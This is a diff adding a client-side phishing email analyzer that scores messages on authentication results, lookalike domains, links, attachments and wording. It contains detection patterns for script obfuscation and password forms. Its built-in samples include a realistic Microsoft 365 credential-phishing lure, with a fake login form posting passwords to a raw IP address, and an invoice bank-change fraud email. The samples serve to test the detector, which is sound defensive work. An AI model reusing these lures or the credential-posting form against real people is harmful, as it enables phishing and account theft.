+    if(/type\s*=\s*["']?password/.test(t))F('inside','fail','Asks for a password.',40);if(/atob\(|unescape\(|eval\(|fromcharcode|document\.write/.test(t))F('inside','warn','Uses hidden or scrambled script.',15);
+    if(/window\.location|location\.(href|replace)|http-equiv\s*=\s*["']?refresh/.test(t))F('inside','warn','Redirects you to another site.',12)}
+  if(k==='rtf'&&/\\objdata|\\objupdate/.test(binStr(u)))F('inside','fail','Contains an embedded object, a common exploit carrier.',30);
+  return {name,ext,kind,size:u.length,f,hash:await sha(u)}};
+
+/* ---------- the analysis ---------- */
+const W=[
+ ['pressure to act fast',/\b(urgent(ly)?|immediately|right away|within (12|24|48) hours|final (notice|warning|reminder)|act now|expires? (today|soon)|last chance|will be (suspended|closed|locked|deleted|terminated|disabled|deactivated))\b/i,6],
+ ['asks you to sign in or verify an account',/\b(verify (your )?(account|identity|email|mailbox)|confirm (your )?(password|account|identity|credentials)|password (will )?expir(e|es|ed|ation)|re-?validate|unusual sign-?in|sign-?in attempt|mailbox (is )?(full|over quota)|storage (is )?full|update (your )?(payment|billing) (info|information|details|method)|keep (my |your )?(current |same )?password|unlock your account)\b/i,10],
+ ['money, payment changes or gift cards',/\b(wire transfer|bank(ing)? (details|information|account) (have |has )?(changed|been updated|updated)|update(d)? (our |the )?(bank(ing)?|payment|remittance) (details|information|instructions)|new (bank|account) details|gift ?cards?|bitcoin|crypto(currency)? wallet|overdue (invoice|payment)|payment (failed|declined|overdue)|refund (is )?(pending|available)|outstanding balance)\b/i,12],
+ ['a generic greeting instead of your name',/\b(dear (valued )?(customer|user|client|member|account holder)|hello (user|customer))\b/i,4],
+ ['secrecy or a "quick favor" ask, common in CEO fraud',/(keep (this|it) (confidential|between us)|are you available\??|are you at your desk|quick favou?r)/i,10]];
+const AUTHMAP={
+ spf:{pass:['pass','The sending server is allowed to send for this domain.',0],fail:['fail','The sending server is not authorized to send for this domain.',22],softfail:['fail','Soft fail: the domain says this server probably shouldn\'t send its mail.',14],neutral:['warn','Neutral: the domain makes no claim about this server.',6],none:['warn','The sender\'s domain publishes no SPF record.',6],temperror:['warn','The check hit a temporary error.',4],permerror:['warn','The domain\'s SPF record is broken.',6]},
+ dkim:{pass:['pass','Signed by the sender, and not changed in transit.',0],fail:['fail','The signature is invalid: forged or altered.',16],none:['warn','The message isn\'t signed.',6],neutral:['warn','The signature couldn\'t be judged.',4],policy:['warn','The signature wasn\'t accepted by policy.',6],temperror:['warn','The check hit a temporary error.',4],permerror:['warn','The signature is malformed.',8]},
+ dmarc:{pass:['pass','The From address lines up with a passing SPF or DKIM check.',0],fail:['fail','The From domain failed its own DMARC check, a strong sign of spoofing.',30],none:['warn','The sender\'s domain has no DMARC policy, so it is easy to spoof.',6],bestguesspass:['warn','No DMARC record. The mail server guessed it would pass.',3],temperror:['warn','The check hit a temporary error.',4],permerror:['warn','The domain\'s DMARC record is broken.',6]}};
+
+const analyze=async(raw,opts={})=>{
+  let msg=parseEntity(raw),inner=false;
+  const wrapped=leaves(msg).find(l=>l.type==='message/rfc822'||/\.eml$/i.test(fname(l)));
+  if(wrapped){msg=parseEntity(binStr(bytesOf(wrapped)));inner=true}
+  const rows=[];const add=(g,label,st,detail,pen=0)=>rows.push({g,label,st,detail,pen});
+  const G1='Sender authentication',G2='Sender identity',G3='Links',G4='Attachments',G5='Wording';
+  const from=addr(msg.get('from')),rt=addr(msg.get('reply-to')),rp=addr(msg.get('return-path'));
+  const subject=msg.get('subject');
+  const ls=leaves(msg);const ph=ls.find(l=>l.type==='text/plain'&&!isAtt(l)),hh=ls.find(l=>l.type==='text/html'&&!isAtt(l));
+  const plain=ph?dec(bytesOf(ph),ph.ct.charset):'',html=hh?dec(bytesOf(hh),hh.ct.charset):'';
+  const body=plain||strip(html);
+
+  // authentication
+  const ars=msg.hs.filter(h=>h[0]==='authentication-results').map(h=>h[1]);const rspf=msg.get('received-spf');const auth={};
+  for(const ar of ars)for(const m of ar.matchAll(/\b(spf|dkim|dmarc|compauth)\s*=\s*([a-z]+)/gi)){const k=m[1].toLowerCase();if(!auth[k])auth[k]=m[2].toLowerCase()}
+  if(!auth.spf&&rspf)auth.spf=((rspf.match(/^\s*(\w+)/)||[])[1]||'').toLowerCase();
+  const hasAuth=ars.length>0||!!rspf;
+  for(const [k,label] of [['spf','SPF'],['dkim','DKIM'],['dmarc','DMARC']]){const v=auth[k];
+    if(!hasAuth)add(G1,label,'na','Not found. The headers that hold this result are missing.');
+    else if(!v)add(G1,label,'warn','No '+label+' result was recorded.',4);
+    else{const r=AUTHMAP[k][v]||['warn','Result: '+v,6];add(G1,label,r[0],r[1],r[2])}}
+  if(auth.dmarc==='pass')rows.forEach(r=>{if(r.g===G1&&r.st==='warn')r.pen=Math.min(r.pen,2)});
+  if(auth.compauth==='fail')add(G1,'Microsoft composite check','fail','Microsoft 365 judged the sender as not authenticated.',12);
+  const scl=msg.get('x-ms-exchange-organization-scl'),sflag=msg.get('x-spam-flag'),sstat=msg.get('x-spam-status');
+  if(scl!==''||sflag||sstat){const spam=(+scl>=5)||/yes/i.test(sflag)||/^\s*yes/i.test(sstat);
+    add(G1,'Spam filter',spam?'warn':'pass',spam?'Your mail server\'s spam filter flagged it'+(scl!==''?' (SCL '+scl+')':'')+'.':'Your mail server\'s spam filter didn\'t flag it.',spam?12:0)}
+
+  // identity
+  const nb=from.name&&BR.find(b=>b.kw.test(from.name));const emb=/@/.test(from.name)?addr(from.name):null;
+  if(!from.a)add(G2,'Display name','na','No From address found.');
+  else if(nb&&(FREE.has(from.org)||!legit(nb,from.dom)))add(G2,'Display name','fail','Says "'+from.name+'" but was sent from '+from.dom+', which isn\'t a '+nb.n+' domain.',30);
+  else if(emb&&emb.org&&emb.org!==from.org)add(G2,'Display name','fail','The name shows '+emb.a+' but the real sender is '+from.a+'.',25);
+  else if(nb)add(G2,'Display name','pass','Claims to be '+nb.n+' and really comes from a '+nb.n+' domain.');
+  else add(G2,'Display name','pass','No brand name borrowed in the display name.');
+
+  const links=[];const seen=new Set();
+  const addLink=(href,text)=>{href=(href||'').trim();if(!href||/^(mailto:|tel:|#|cid:|sms:)/i.test(href)||seen.has(href))return;seen.add(href);
+    let u;try{u=new URL(href)}catch(e){return}let via='';
+    for(let i=0;i<3;i++){const h=u.hostname;let inn=null;if(/safelinks\.protection\.outlook\.com$/i.test(h))inn=u.searchParams.get('url');else if(/(^|\.)google\.[a-z.]+$/i.test(h)&&u.pathname==='/url')inn=u.searchParams.get('q')||u.searchParams.get('url');
+      if(!inn)break;try{u=new URL(inn);via=/safelinks/i.test(h)?'Safe Links':'a Google redirect'}catch(e){break}}
+    const host=u.hostname.toLowerCase().replace(/^\[|\]$/g,'');const fl=[];
+    if(/^(javascript|data|vbscript):$/i.test(u.protocol))fl.push(['fail','Runs script or embeds data instead of opening a page',25,'dest']);
+    else{if(/^\d{1,3}(\.\d{1,3}){3}$/.test(host)||host.includes(':'))fl.push(['fail','Goes to a raw IP address, not a named site',20,'dest']);
+      if(SHORT.has(host))fl.push(['warn','Shortened link hides the real destination',8,'dest']);
+      if(FREEHOST.some(d=>host===d||host.endsWith('.'+d)))fl.push(['warn','Free site or file host often used for phishing pages',10,'dest']);
+      if(/\.(exe|scr|zip|rar|7z|iso|img|js|vbs|hta|msi|bat|cmd|ps1|lnk|jar|apk)$/i.test(u.pathname))fl.push(['fail','Downloads a file directly',20,'dest']);
+      if(u.protocol==='http:')fl.push(['warn','Not encrypted (http, not https)',3,'dest']);
+      const tm=(text.match(/\b(?:https?:\/\/)?((?:[a-z0-9-]+\.)+(?:com|net|org|gov|edu|io|co|us|uk|ca|de|au|info|biz|me|app|dev|ai|ly|tv|gg|us))\b/i)||[])[1];
+      if(tm&&host&&org(tm)!==org(host))fl.push(['fail','Text shows '+tm.toLowerCase()+' but it goes to '+host,20,'match']);
+      const lk=look(host);if(lk)fl.push(lk.kind==='puny'?['warn','Uses a punycode name that can disguise lookalike letters',15,'look']:[lk.kind==='typo'?'fail':'warn',(lk.kind==='typo'?'Lookalike of ':'Borrows the name of ')+lk.b.n+' on a domain '+lk.b.n+' doesn\'t own',lk.kind==='typo'?30:15,'look'])}
+    links.push({text,host,url:u.href,via,fl})};
+  for(const m of html.matchAll(/<a\b[^>]*?\bhref\s*=\s*(?:"([^"]*)"|'([^']*)'|([^\s>]+))[^>]*>([\s\S]*?)<\/a>/gi))addLink(ent(m[1]??m[2]??m[3]??''),strip(m[4]).replace(/\s+/g,' ').slice(0,140));
+  if(!html)for(const m of plain.matchAll(/\bhttps?:\/\/[^\s<>"'()\[\]]+/gi))addLink(m[0].replace(/[.,;:!?]+$/,''),'');
+
+  const hits=[],hd=new Set();for(const [role,a] of [['Sender',from],['Reply-To',rt],['Return-Path',rp]]){if(!a.dom||hd.has(a.dom))continue;hd.add(a.dom);const lk=look(a.dom);if(lk)hits.push(lk.kind==='puny'?{st:'warn',pen:15,t:role+' '+a.dom+' uses a punycode name that can disguise lookalike letters.'}:{st:'fail',pen:lk.kind==='typo'?35:30,t:role+' '+a.dom+(lk.kind==='typo'?' is a lookalike of ':' borrows the name of ')+lk.b.n+'.'})}
+  for(const l of links)for(const f of l.fl)if(f[3]==='look')hits.push({st:f[0],pen:f[2],t:'Link to '+l.host+': '+f[1].toLowerCase()+'.'});
+  if(!hits.length)add(G2,'Lookalike domains','pass','No domain imitates a known brand.');
+  else add(G2,'Lookalike domains',hits.some(h=>h.st==='fail')?'fail':'warn',hits.slice(0,3).map(h=>h.t).join(' ')+(hits.length>3?' And '+(hits.length-3)+' more.':''),Math.min(45,Math.max(...hits.map(h=>h.pen))+5*(hits.length-1)));
+
+  if(!rt.a)add(G2,'Reply-To','pass','Replies go back to the sender.');
+  else if(rt.org===from.org)add(G2,'Reply-To','pass','Replies go to the sender\'s own domain.');
+  else{const fr=FREE.has(rt.org)&&!FREE.has(from.org);add(G2,'Reply-To',fr?'fail':'warn','Replies would go to '+rt.a+', not to '+(from.dom||'the sender')+(fr?', and that is a free webmail account.':'.'),fr?22:12)}
+  if(rp.a&&from.org)add(G2,'Return-Path',rp.org===from.org?'pass':'info',rp.org===from.org?'Bounces go to the sender\'s own domain.':'Bounces go to '+rp.dom+'. Normal for mailing services, worth a look if other checks fail.');
+  if(/^\s*re\s*:/i.test(subject))add(G2,'Reply thread',(msg.get('in-reply-to')||msg.get('references'))?'pass':'warn',(msg.get('in-reply-to')||msg.get('references'))?'Part of a real conversation thread.':'Subject starts with RE: but the message isn\'t part of any thread. Scammers fake replies to look familiar.',(msg.get('in-reply-to')||msg.get('references'))?0:8);
+  const fwd=!inner&&/(-{3,}\s*forwarded message|begin forwarded message:|^from:.*\n(sent|date):)/im.test(body);
+  if(fwd)add(G2,'Forwarded copy','warn','This looks like a normal forward, so the checks above describe the forwarder, not the original sender. Get the original as an attachment or download.',0);
+
+  // links rows
+  if(!links.length)add(G3,'Links','pass','No links in the message.');
+  else{const mm=links.filter(l=>l.fl.some(f=>f[3]==='match'));
+    add(G3,'Links match their text',mm.length?'fail':'pass',mm.length?mm.slice(0,2).map(l=>l.fl.find(f=>f[3]==='match')[1]+'.').join(' '):'No link shows one address while going to another.',mm.length?Math.min(30,20+5*(mm.length-1)):0);
+    const kinds={};for(const l of links)for(const f of l.fl)if(f[3]==='dest'){kinds[f[1]]=kinds[f[1]]||{n:0,st:f[0],pen:f[2]};kinds[f[1]].n++}
+    const ks=Object.entries(kinds);
+    add(G3,'Link destinations',ks.some(([,v])=>v.st==='fail')?'fail':ks.length?'warn':'pass',ks.length?ks.map(([t,v])=>t+(v.n>1?' ('+v.n+' links)':'')).join('. ')+'.':'All '+links.length+' link'+(links.length>1?'s go':' goes')+' to ordinary named sites.',Math.min(35,ks.reduce((a,[,v])=>a+v.pen,0)))}
+
+  // attachments
+  const atts=[];for(const l of ls)if(isAtt(l)&&l!==wrapped)atts.push(await inspect(l));
+  if(!atts.length)add(G4,'Attachments','pass','No attachments.');
+  else for(const [row,label,ok] of [['type','File types','Common, low-risk file types.'],['real','Files are what they claim','Each file\'s contents match its name.'],['inside','Hidden content','No macros, scripts, forms or locked archives found.']]){
+    const fs=atts.flatMap(a=>a.f.filter(x=>x.row===row).map(x=>({...x,txt:a.name+': '+x.txt})));const bad=fs.filter(x=>x.st!=='info');
+    if(!bad.length)add(G4,label,fs.length?'info':'pass',fs.length?fs.map(x=>x.txt).join(' '):ok);
+    else add(G4,label,bad.some(x=>x.st==='fail')?'fail':'warn',bad.slice(0,3).map(x=>x.txt).join(' '),Math.min(45,Math.max(...bad.map(x=>x.pen))+5*(bad.length-1)))}
+
+  // wording
+  const txt=subject+'\n'+body;const wh=[];for(const [t,re,p] of W){const m=txt.match(re);if(m)wh.push({t,p,q:m[0].trim()})}
+  add(G5,'Pressure and requests',!wh.length?'pass':wh.length===1?'warn':'fail',!wh.length?'Nothing pushy or unusual in the wording.':wh.map(w=>w.t+' ("'+w.q+'")').join('; ')+'.',Math.min(28,wh.reduce((a,w)=>a+w.p,0)));
+
+  // score
+  const pen=rows.reduce((a,r)=>a+r.pen,0);let score=Math.round(Math.max(2,Math.min(98,100-pen)));let conf='';
+  if(!hasAuth||fwd){score=Math.min(score,72);conf=fwd?'This is a regular forward, so the sender can\'t be verified. The score is capped until you check the original.':'No authentication results were found, so the sender can\'t be verified. The score is capped until you check the original with full headers.'}
+  if(!from.a&&!body)throw new Error('No email headers or message text found.');
+  const why=rows.filter(r=>r.pen>=8).sort((a,b)=>b.pen-a.pen).slice(0,4).map(r=>r.label+': '+r.detail);
+  if(!why.length)why.push(score>=75?'Authentication passed and nothing in the sender, links, attachments or wording stood out.':'Several small warnings add up. See the checklist.');
+  if(opts.noHeaders&&!inner&&!hasAuth)conf='This Outlook file has no internet headers. That\'s normal for items saved from Sent Items or Drafts, or created inside Outlook, but it means the sender can\'t be verified, so the score is capped.';
+  if(inner)conf=(conf?conf+' ':'')+'Found the original email attached and checked that one.';
+  const rec=msg.hs.filter(h=>h[0]==='received').map(h=>h[1]);let ip='';
+  for(let i=rec.length-1;i>=0&&!ip;i--){for(const m of rec[i].matchAll(/\[(\d{1,3}(?:\.\d{1,3}){3})\]/g)){if(!/^(10\.|127\.|192\.168\.|172\.(1[6-9]|2\d|3[01])\.)/.test(m[1])){ip=m[1];break}}}
+  const info=[['From',msg.get('from')],['Reply-To',msg.get('reply-to')],['Return-Path',msg.get('return-path')],['To',msg.get('to')],['Subject',subject],['Date',msg.get('date')],['Origin IP',ip]].filter(x=>x[1]);
+  return {score,subject,rows,why,conf,info,links,atts,body}};
+
+/* ---------- samples ---------- */
+const le=(v,b)=>Array.from({length:b},(_,i)=>v>>(8*i)&255);
+const makeZip=(name,data)=>{const n=[...new TextEncoder().encode(name)],d=[...new TextEncoder().encode(data)];
+  const loc=[0x50,0x4b,3,4,...le(20,2),0,0,0,0,...le(0,4),...le(0,4),...le(d.length,4),...le(d.length,4),...le(n.length,2),0,0];
+  const cen=[0x50,0x4b,1,2,...le(20,2),...le(20,2),0,0,0,0,...le(0,4),...le(0,4),...le(d.length,4),...le(d.length,4),...le(n.length,2),0,0,0,0,0,0,0,0,...le(0,4),...le(0,4),...n];
+  const off=loc.length+n.length+d.length;return new Uint8Array([...loc,...n,...d,...cen,0x50,0x4b,5,6,0,0,0,0,1,0,1,0,...le(cen.length,4),...le(off,4),0,0])};
+const wrap76=s=>s.replace(/.{76}/g,'$&\n');
+const SAMPLES={
+ phish:()=>['Return-Path: <bounce@rnicrosoft-secure.com>','Received: from mail.rnicrosoft-secure.com (unknown [185.234.72.19]) by mx.example.net with ESMTP; Tue, 8 Dec 2026 09:14:02 -0500',
+  'Authentication-Results: mx.example.net; spf=softfail (domain does not designate 185.234.72.19) smtp.mailfrom=rnicrosoft-secure.com; dkim=none; dmarc=fail (p=NONE) header.from=rnicrosoft-secure.com',
+  'From: "Microsoft 365 Security" <no-reply@rnicrosoft-secure.com>','Reply-To: helpdesk.verify365@gmail.com','To: you@example.com','Subject: RE: Action required: your password expires today','Date: Tue, 8 Dec 2026 09:14:00 -0500','MIME-Version: 1.0','Content-Type: multipart/mixed; boundary="b1"','',
+  '--b1','Content-Type: text/html; charset=utf-8','','<p>Dear user,</p><p>Your Microsoft 365 password expires within 24 hours. Verify your account immediately or your mailbox will be suspended.</p><p><a href="http://185.234.72.19/o365/login.php">https://account.microsoft.com/security</a></p><p><a href="https://bit.ly/3kQx9Zp">Keep my current password</a></p>',
+  '--b1','Content-Type: text/html; name="Invoice_4471.pdf.html"','Content-Disposition: attachment; filename="Invoice_4471.pdf.html"','Content-Transfer-Encoding: base64','',
+  wrap76(btoa('<html><body><h2>Sign in to view your document</h2><form action="https://185.234.72.19/collect.php" method="post"><input name="login"><input type="password" name="pw"><button>Sign in</button></form><script>var u=atob("aHR0cHM6Ly9leGFtcGxlLmNvbQ==");<\/script></body></html>')),'--b1--',''].join('\n'),
+ sus:()=>['Return-Path: <ap.billing.dept@gmail.com>','Received: from mail-sor-f41.google.com (mail-sor-f41.google.com [209.85.220.41]) by mx.example.net; Wed, 9 Dec 2026 15:02:11 -0500',
+  'Authentication-Results: mx.example.net; spf=pass smtp.mailfrom=gmail.com; dkim=pass header.d=gmail.com; dmarc=pass (p=NONE) header.from=gmail.com',
+  'From: Accounts Payable <ap.billing.dept@gmail.com>','Reply-To: ap.remittance@outlook.com','To: you@example.com','Subject: RE: Updated banking details for open invoices','Date: Wed, 9 Dec 2026 15:02:00 -0500','MIME-Version: 1.0','Content-Type: multipart/mixed; boundary="s1"','',
+  '--s1','Content-Type: text/plain; charset=utf-8','','Hi,\n\nPlease note our bank details have changed. Use the new account on the attached remittance form for all open invoices and confirm once updated. We need this processed immediately to avoid a late fee.\n\nThanks,\nAccounts Payable',
+  '--s1','Content-Type: application/zip; name="Remittance_Form.zip"','Content-Disposition: attachment; filename="Remittance_Form.zip"','Content-Transfer-Encoding: base64','',wrap76(btoa(binStr(makeZip('Remittance_Form.pdf','%PDF-1.4 sample remittance form')))),'--s1--',''].join('\n'),
+ clean:()=>['Return-Path: <noreply@steampowered.com>','Received: from smtp-01.steampowered.com (smtp-01.steampowered.com [208.64.202.36]) by mx.example.net; Thu, 10 Dec 2026 13:00:05 -0500',
+  'Authentication-Results: mx.example.net; spf=pass smtp.mailfrom=steampowered.com; dkim=pass header.d=steampowered.com; dmarc=pass (p=REJECT) header.from=steampowered.com',
+  'From: Steam <noreply@steampowered.com>','To: you@example.com','Subject: An item on your wishlist is on sale!','Date: Thu, 10 Dec 2026 13:00:00 -0500','List-Unsubscribe: <https://store.steampowered.com/account/emailoptout>','MIME-Version: 1.0','Content-Type: multipart/alternative; boundary="c1"','',
+  '--c1','Content-Type: text/plain; charset=utf-8','','Hello,\n\nAn item on your Steam wishlist is now on sale. View your wishlist: https://store.steampowered.com/wishlist\n\nThe Steam Team',
+  '--c1','Content-Type: text/html; charset=utf-8','','<p>Hello,</p><p>An item on your Steam wishlist is now on sale.</p><p><a href="https://store.steampowered.com/wishlist">View your wishlist</a></p><p><a href="https://store.steampowered.com/account/emailoptout">Unsubscribe</a></p>','--c1--',''].join('\n')};
+const NAMES={phish:'Sample phishing email',sus:'Sample suspicious email',clean:'Sample clean email'};
+/* ---------- Outlook .msg support ---------- */
+// The .msg container is read by the open-source msgreader library (pinned version, loaded from jsDelivr, runs locally).
+// Its fields are then re-packed into a standard .eml so every check above works unchanged.
+let MRP=null;
+const loadMR=()=>MRP||(MRP=import('https://cdn.jsdelivr.net/npm/@kenjiuno/msgreader@1.22.0/+esm').then(m=>{const C=(m.default&&m.default.default)||m.default||m.MsgReader;if(typeof C!=='function')throw new Error('reader not found');return C}).catch(e=>{MRP=null;throw new Error('The Outlook reader couldn\'t load from cdn.jsdelivr.net. Check your connection and try again.')}));
+// Outlook often stores the body as compressed RTF ("LZFu", MS-OXRTFCP). Small decompressor:
+const PRE='{\\rtf1\\ansi\\mac\\deff0\\deftab720{\\fonttbl;}{\\f0\\fnil \\froman \\fswiss \\fmodern \\fscript \\fdecor MS Sans SerifSymbolArialTimes New RomanCourier{\\colortbl\\red0\\green0\\blue0\r\n\\par \\pard\\plain\\f0\\fs20\\b\\i\\u\\tab\\tx';
+const lzfu=u=>{if(!u||u.length<16)return '';const dv=new DataView(u.buffer,u.byteOffset,u.byteLength);const csize=dv.getUint32(0,true),rsize=dv.getUint32(4,true),type=dv.getUint32(8,true);
+  if(type===0x414c454d)return binStr(u.subarray(16,16+rsize));if(type!==0x75465a4c)return '';
+  const D=new Uint8Array(4096);for(let i=0;i<PRE.length;i++)D[i]=PRE.charCodeAt(i);let w=PRE.length,p=16;const out=[],end=Math.min(u.length,csize+4);
+  outer:while(p<end){const ctl=u[p++];for(let b=0;b<8;b++){if(p>=end)break outer;
+    if(ctl&(1<<b)){if(p+1>=end)break outer;const v=u[p]<<8|u[p+1];p+=2;const off=v>>4,len=(v&15)+2;if(off===w)break outer;for(let k=0;k<len;k++){const c=D[(off+k)&4095];out.push(c);D[w]=c;w=(w+1)&4095}}
+    else{const c=u[p++];out.push(c);D[w]=c;w=(w+1)&4095}}}
+  return binStr(new Uint8Array(out))};
+const rtfLinks=r=>{const s=new Set();for(const m of r.matchAll(/HYPERLINK\s+\\?"([^"\\]+)/g))s.add(m[1]);for(const m of r.matchAll(/href\s*=\s*\\?["']?([^"'\s>\\}]+)/gi))s.add(m[1]);return [...s].filter(x=>/^https?:/i.test(x))};
+const b64enc=u=>{let s='';for(let i=0;i<u.length;i+=0x8000)s+=String.fromCharCode.apply(null,u.subarray(i,i+0x8000));return btoa(s).replace(/.{76}/g,'$&\n')};
+const u8=x=>x instanceof Uint8Array?x:new Uint8Array(x);
+const utf8b64=s=>b64enc(new TextEncoder().encode(s));
+const safeName=s=>String(s||'attachment').replace(/["\\\r\n]/g,'_');
+const DROPH=/^(content-type|content-transfer-encoding|mime-version|content-disposition)$/i;
+const cleanHdrs=h=>{const out=[];let skip=false;for(const l of h.replace(/\r\n?/g,'\n').split('\n')){if(/^[ \t]/.test(l)){if(!skip)out.push(l);continue}if(!l.trim())continue;const i=l.indexOf(':');if(i<1)continue;skip=DROPH.test(l.slice(0,i).trim());if(!skip)out.push(l)}return out.join('\n')};
+const msgToEmlFields=(fd,getAtt,depth=0)=>{
+  const hdr=(fd.headers||'').trim();const has=/(^|\n)(received|authentication-results|from):/i.test(hdr);let H;
+  if(has)H=cleanHdrs(hdr);
+  else{const em=[fd.senderSmtpAddress,fd.senderEmail].find(x=>x&&String(x).includes('@'))||'';const q=s=>'"'+String(s).replace(/["\\\r\n]/g,' ')+'"';
+    const to=(fd.recipients||[]).map(r=>r.smtpAddress||r.email||r.name).filter(Boolean).join(', ');
+    H=[(em||fd.senderName)?'From: '+(fd.senderName?q(fd.senderName)+' ':'')+(em?'<'+em+'>':''):'',fd.subject?'Subject: '+String(fd.subject).replace(/[\r\n]+/g,' '):'',to?'To: '+to:''].filter(Boolean).join('\n')}
+  const P=[];
+  if(fd.body)P.push('Content-Type: text/plain; charset=utf-8\nContent-Transfer-Encoding: base64\n\n'+utf8b64(fd.body));
+  let html=fd.bodyHtml||'';
+  if(!html&&fd.html){const hb=u8(fd.html);try{html=new TextDecoder('utf-8',{fatal:true}).decode(hb)}catch(e){html=new TextDecoder('windows-1252').decode(hb)}}
+  if(!html&&fd.compressedRtf){const r=lzfu(u8(fd.compressedRtf));const ls=rtfLinks(r);if(ls.length)html=ls.map(x=>'<a href="'+x.replace(/"/g,'&quot;')+'"></a>').join('\n')}
+  if(html)P.push('Content-Type: text/html; charset=utf-8\nContent-Transfer-Encoding: base64\n\n'+utf8b64(html));
+  for(const a of fd.attachments||[]){try{
+    if(a.innerMsgContent&&a.innerMsgContentFo&&depth<3){const inner=msgToEmlFields(a.innerMsgContentFo,getAtt,depth+1);
+      P.push('Content-Type: message/rfc822\nContent-Disposition: attachment; filename="'+safeName((a.name||a.fileName||'embedded')+'.eml')+'"\nContent-Transfer-Encoding: base64\n\n'+utf8b64(inner.eml));continue}
+    const g=getAtt(a);if(!g||!g.content)continue;const name=safeName(g.fileName||a.fileName||a.fileNameShort);
+    const mt=/^[\w.+-]+\/[\w.+-]+$/.test(a.attachMimeTag||'')?a.attachMimeTag:'application/octet-stream';
+    P.push('Content-Type: '+mt+'; name="'+name+'"\nContent-Disposition: attachment; filename="'+name+'"\nContent-Transfer-Encoding: base64\n\n'+b64enc(u8(g.content)))}catch(e){}}
+  const B='msgpart'+depth+Math.random().toString(36).slice(2,10);
+  return {eml:H+'\nMIME-Version: 1.0\nContent-Type: multipart/mixed; boundary="'+B+'"\n\n'+P.map(x=>'--'+B+'\n'+x).join('\n')+'\n--'+B+'--\n',noHeaders:!has}};
+const msgToEml=async bytes=>{const MR=await loadMR();const r=new MR(bytes.buffer.slice(bytes.byteOffset,bytes.byteOffset+bytes.byteLength));
+  const fd=r.getFileData();if(!fd||fd.error)throw new Error(fd&&fd.error?String(fd.error):'This doesn\'t look like an Outlook email.');
+  return msgToEmlFields(fd,a=>r.getAttachment(a))};
+window.EC={analyze,SAMPLES,msgToEml,msgToEmlFields,lzfu};
+}
+</script>
+<script>
+{
+if(typeof document!=='undefined'){
+const $=s=>document.querySelector(s);
+const esc=s=>String(s??'').replace(/[&<>"']/g,c=>({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[c]));
+const CH={pass:['Pass','✓'],warn:['Warn','!'],fail:['Fail','✕'],info:['Info','i'],na:['n/a','–']};
+const chip=s=>'<span class="chip '+s+'"><b aria-hidden="true">'+CH[s][1]+'</b>'+CH[s][0]+'</span>';
+const defang=u=>u.replace(/^http/i,'hxxp').replace(/\./g,'[.]');
+const size=n=>n<1024?n+' B':n<1048576?(n/1024).toFixed(1)+' KB':(n/1048576).toFixed(1)+' MB';
+const say=t=>{$('#msg').textContent=t};
+const render=(r,label)=>{
+  const v=r.score>=75?['ok','Looks legitimate']:r.score>=45?['mid','Suspicious: verify before acting']:['bad','Likely phishing or malicious'];
+  $('#verdict').className='verdict '+v[0];$('#vlab').textContent=v[1];$('#pct').textContent=r.score;
+  $('#vsub').textContent=(label?label+'. ':'')+'Subject: '+(r.subject||'(none)');
+  $('#gauge').style.setProperty('--p',r.score);$('#gauge').setAttribute('aria-label','Legitimacy '+r.score+' percent');
+  $('#why').innerHTML=r.why.map(t=>'<li>'+esc(t)+'</li>').join('');$('#conf').textContent=r.conf;
+  const c={fail:0,warn:0,pass:0};r.rows.forEach(x=>{if(x.st in c)c[x.st]++});
+  $('#tally').textContent=c.fail+' failed, '+c.warn+' warning'+(c.warn===1?'':'s')+', '+c.pass+' passed. Failures weigh the most in the score.';
+  const gs=[...new Set(r.rows.map(x=>x.g))];
+  $('#checks').innerHTML=gs.map(g=>'<tr class="grp"><th colspan="3">'+esc(g)+'</th></tr>'+r.rows.filter(x=>x.g===g).map(x=>'<tr><td class="k">'+esc(x.label)+'</td><td>'+chip(x.st)+'</td><td>'+esc(x.detail)+'</td></tr>').join('')).join('');
+  $('#info').innerHTML=r.info.map(([k,val])=>'<tr><td class="k">'+esc(k)+'</td><td class="v">'+esc(val)+'</td></tr>').join('')||'<tr><td class="empty">No headers found.</td></tr>';
+  $('#links').innerHTML=r.links.length?'<div class="scroll"><table class="stack"><thead><tr><th>Shows</th><th>Really goes to</th><th>Flags</th></tr></thead><tbody>'+r.links.map(l=>'<tr><td>'+esc(l.text||'(plain web address)')+'</td><td><span class="url">'+esc(defang(l.url.length>160?l.url.slice(0,160)+'…':l.url))+'</span>'+(l.via?'<br><small>Unwrapped from '+esc(l.via)+'</small>':'')+'</td><td>'+(l.fl.length?'<ul class="flags">'+l.fl.map(f=>'<li>'+chip(f[0])+' '+esc(f[1])+'</li>').join('')+'</ul>':chip('pass'))+'</td></tr>').join('')+'</tbody></table></div>':'<p class="empty">No links found.</p>';
+  $('#atts').innerHTML=r.atts.length?r.atts.map(a=>'<div class="att"><h3>'+esc(a.name)+'</h3><p class="meta">'+esc(size(a.size))+'. Contents look like: '+esc(a.kind)+'</p>'+(a.f.length?'<ul class="flags">'+a.f.map(f=>'<li>'+chip(f.st)+' '+esc(f.txt)+'</li>').join('')+'</ul>':'<p class="meta">'+chip('pass')+' Nothing unusual found.</p>')+(a.hash?'<div class="hash"><code>SHA-256 '+esc(a.hash)+'</code><button class="btn" type="button" data-copy="'+esc(a.hash)+'">Copy hash</button><a href="https://www.virustotal.com/gui/file/'+esc(a.hash)+'" target="_blank" rel="noopener noreferrer">Look up on VirusTotal</a></div>':'')+'</div>').join(''):'<p class="empty">No attachments.</p>';
+  $('#body').textContent=r.body?r.body.slice(0,8000)+(r.body.length>8000?'\n…':''):'(no message text)'};
+const run=async(raw,label)=>{say('');try{render(await window.EC.analyze(raw),label)}catch(e){say('Couldn\'t read that as an email. '+e.message)}};
+const binStr=u=>{let s='';for(let i=0;i<u.length;i+=8192)s+=String.fromCharCode.apply(null,u.subarray(i,i+8192));return s};
+const load=async f=>{if(!f)return;const u=new Uint8Array(await f.arrayBuffer());
+  if(u[0]===0xD0&&u[1]===0xCF&&u[2]===0x11&&u[3]===0xE0){say('Reading the Outlook file…');
+    try{const m=await window.EC.msgToEml(u);say('');render(await window.EC.analyze(m.eml,{noHeaders:m.noHeaders}),f.name+' (Outlook file)')}
+    catch(e){say('Couldn\'t read that Outlook file. '+e.message)}return}
+  if(!u.length)return say('That file is empty.');run(binStr(u),f.name)};
+$('#file').addEventListener('change',e=>{load(e.target.files[0]);e.target.value=''});
+const dz=$('#drop');
+['dragenter','dragover'].forEach(t=>dz.addEventListener(t,e=>{e.preventDefault();dz.classList.add('over')}));
